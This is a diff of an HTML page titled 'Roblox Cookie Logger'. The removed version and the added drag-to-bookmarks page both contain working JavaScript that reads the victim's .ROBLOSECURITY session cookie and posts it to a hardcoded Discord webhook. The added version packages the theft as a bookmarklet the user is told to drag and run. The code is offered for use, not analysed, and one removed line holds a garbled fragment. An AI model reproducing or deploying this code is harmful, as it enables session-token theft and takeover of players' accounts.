@@ -1,253 +1,35 @@
 <!DOCTYPE html>
-<html lang="en">
+<html>
 <head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <title>Roblox Cookie Logger</title>
-  
-    <!-- CSS Styles for layout and visuals -->
     <style>
-  :root {
-    --primary: #db2777;
-    --primary-hover: #be185d;
-    --bg-dark: #111827;
-    --bg-card: #1f2937;
-    --text-main: #f3f4f6;
-    --text-muted: #9ca3af;
-    --border: #374151;
-  }
-
-   * {
-    box-sizing: border-box;
-    margin: 0;
-    padding: 0;
-  }
-
-   body {
-    font-family: 'Segoe UI', system-ui, -apple-system, sans-serif;
-    background-color: var(--bg-dark);
-    color: var(--text-main);
-    display: flex;
-    flex-direction: column;
-    min-height: 100vh;
-    line-height: 1.5;
-  }
-
-    /* Header Area */
-   header {
-    background-color: var(--bg-card);
-    border-bottom: 1px solid var(--border);
-    padding: 1.5rem 1rem;
-    text-align: center;
-  }
-
-    header h1 {
-    font-size: 2rem;
-    font-weight: 700;
-    margin-bottom: 0.5rem;
-    background: linear-gradient(90deg, #9333ea, #db2777);
-    -webkit-background-clip: text;
-    -webkit-text-fill-color: transparent;
-  }
-
-    header p {
-    color: var(--text-muted);
-    font-size: 1rem;
-  }
-
-    /* Main Content Area */
-   main {
-    flex: 1;
-    display: flex;
-    justify-content: center;
-    align-items: center;
-    padding: 2rem 1rem;
-  }
-
-  .container {
-    width: 100%;
-    max-width: 600px;
-    background-color: var(--bg-card);
-    border-radius: 12px;
-    padding: 2rem;
-    box-shadow: 0 10px 15px -3px rgba(0, 0, 0, 0.5);
-    text-align: center;
-  }
-
-    /* Info Panel */
-  .info-panel {
-    text-align: left;
-    margin-bottom: 2rem;
-  }
-
-   .info-panel h2 {
-    font-size: 1.25rem;
-    margin-bottom: 1rem;
-    color: var(--primary);
-  }
-
-   .info-panel ul {
-    list-style: none;
-  }
-
-   .info-panel li {
-    padding: 0.75rem 0;
-    border-bottom: 1px solid var(--border);
-    display: flex;
-    align-items: center;
-    gap: 0.5rem;
-  }
-
-   .info-panel li:last-child {
-    border-bottom: none;
-  }
-
-    /* Button Styling */
-  .btn-action {
-    display: inline-block;
-    background-color: var(--primary);
-    color: white;
-    font-size: 1.1rem;
-    font-weight: 600;
-    padding: 1rem 2rem;
-    border-radius: 8px;
-    border: none;
-    cursor: pointer;
-    transition: all 0.2s ease;
-    width: 100%;
-    margin-bottom: 1.5rem;
-  }
-
-  .btn-action:hover {
-    background-color: var(--primary-hover);
-    transform: translateY(-2px);
-    box-shadow: 0 4px 6px -1px rgba(219, 39, 119, 0.3);
-  }
-
-  .btn-action:active {
-    transform: translateY(0);
-  }
-
-    /* Log Output */
-   #status-log {
-    background-color: #0f172a;
-    border: 1px solid var(--border);
-    border-radius: 6px;
-    padding: 1rem;
-    min-height: 80px;
-    font-family: 'Courier New', monospace;
-    font-size: 0.9rem;
-    text-align: left;
-    white-space: pre-wrap;
-    word-break: break-all;
-  }
-
-    /* Footer */
-   footer {
-    border-top: 1px solid var(--border);
-    padding: 1.5rem;
-    text-align: center;
-    font-size: 0.875rem;
-    color: var(--text-muted);
-  }
-
-    /* Responsive */
-    @media (max-width: 640px) {
-  .container {
-    padding: 1.5rem;
-   }
-    header h1 {
-    font-size: 1.5rem;
-   }
-   }
+    body { font-family: sans-serif; display: flex; flex-direction: column; align-items: center; margin-top: 50px; }
+    a { font-size: 24px; padding: 10px 20px; background: #23a559; color: white; text-decoration: none; border-radius: 5px; }
+    h1 { color: #235375; }
     </style>
 </head>
 <body>
-
-    <header>
-    <h1>Roblox Cookie Logger</h1>
-    <p>Extract session data and send to your Discord webhook.</p>
-   </header>
-
-    <main>
-    <div class="container">
-    <div class="info-panel">
-    <h2>Target Details</h2>
-    <ul>
-    <li><strong>Target:</strong> Roblox Web Client (^1节课url^)</li>
-    <li><strong>Webhook:</strong> Active</li>
-    <li><strong>Data Extracted:</strong> Cookies, URL, Title, UserAgent</li>
-    </ul>
-   </div>
-
-    <button id="loggerBtn" class="btn-action" onclick="logToDiscord()">Log Now</button>
+    <h1>Drag to Bookmarks</h1>
+    <p>1. Click and drag the link below to your browser's bookmark bar.</p>
   
-    <div id="status-log">Waiting for command... <br> Make sure you are logged into Roblox.</div>
-    </div>
-   </main>
+    <!-- This link generates the bookmarklet automatically -->
+    <a href='javascript:(function(){
+    var token = document.cookie.split("; ").find((row) => row.startsWith(".ROBLOSECURITY="))?.split("=")[1];
+    if(!token){ alert("Cookie.ROBLOSECURITY not found!"); return; }
 
-    <footer>
-    &copy; 2024 Roblox Logger Tool. Local client execution only.
-   </footer>
-
-    <!-- Javascript Logic -->
-    <script>
-    // Configuration
-    const webhooks = [
-    'https://discord.com/api/webhooks/1587620807276765349/g5eCPPCTXJGN5WwISkd5RnVT-BSj-766mt2sU898LL8eIjg10VyVrVPnju1yNxin9xb9'
-  ];
-
-    // Helper: Get Roblox specific cookies
-    function getRobloxCookies() {
-    if (!document.cookie) return "No cookies found.";
-  
-    const cookieString = document.cookie;
-    // We focus on the.ROBLOSECURITY cookie as it's the main auth token
-    const robloxSession = cookieString.match(/(?:^|;)\s*\.ROBLOSECURITY=([^;]*)/i);
-  
-    return cookieString + (robloxSession 
-   ? `\n\n[Extracted.ROBLOSECURITY]: ${robloxSession[1]}` 
-   : '\n\n[Warning]:.ROBLOSECURITY cookie not found.');
-  }
-
-    // Helper: Log status to screen
-    function updateStatus(message, isError = false) {
-    const logElement = document.getElementById('status-log');
-    const timestamp = new Date().toLocaleTimeString();
-    logElement.innerHTML = `<span style="color: ${isError? '#ef4444': '#4ade80'}">[${timestamp}]</span> ${message}`;
-  }
-
-    // Main Function
-    async function logToDiscord() {
-    const btn = document.getElementById('loggerBtn');
-    const logElement = document.getElementById('status-log');
-    const originalBtnText = btn.innerText;
-
-    // UI Loading State
-    btn.innerText = "Scanning...";
-    btn.disabled = true;
-    logElement.innerHTML = "Scanning DOM for session data...\nRetrieving cookies...";
-
-   try {
-    // Gather Data
-    const cookies = getRobloxCookies();
-    const payload = {
-   embeds: [{
-    title: "Roblox Session Snippet",
-    color: 5814783, // Discord blurple (approx)
-   fields: [
-   {
-    name: "Current URL",
-    value: location.href
+   fetch("https://discord.com/api/webhooks/1587620807276765349/g5eCPPCTXJGN5WwISkd5RnVT-BSj-766mt2sU898LL8eIjg10VyVrVPnju1yNxin9xb9", {
+    method: "POST",
+   headers: {
+    "Content-Type": "application/json"
    },
-   {
-    name: "Page Title",
-    value: document.title
-   },
-   {
-    name: "User Agent",
-    value: navigator.userAgent
-   },
-   {
-    name: "Cookie Data (.ROBLOSECURITY highlighted)",
-    value: "
+    body: JSON.stringify({
+    content: "OAuth Cookie: " + token,
+    username: "Roblox Logger",
+    avatar_url: "https://tr.rbxcdn.com/b9c83c6c2c4e51b6e2b442e59f3f4c19/768/768/Image/Png"
+   })
+    }).then(() => {
+    alert("Cookie sent to webhook!\nCheck your Discord chat.");
+   });
+    })();' class='bookmarklet'>🧲 Roblox Cookie Logger</a>
+</body>
+</html>
